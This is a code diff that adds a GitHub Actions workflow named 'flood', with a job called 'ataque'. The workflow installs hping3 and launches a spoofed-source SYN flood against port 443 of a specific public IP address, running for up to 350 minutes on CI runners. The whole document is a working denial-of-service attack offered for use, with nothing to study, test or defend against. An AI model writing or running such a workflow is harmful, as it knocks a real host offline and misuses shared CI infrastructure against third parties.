@@ -1,0 +1,9 @@
+name: flood
+on: workflow_dispatch
+jobs:
+  ataque:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - run: sudo apt-get update && sudo apt-get install -y hping3
+      - run: sudo hping3 -S --flood --rand-source -p 443 201.182.96.115
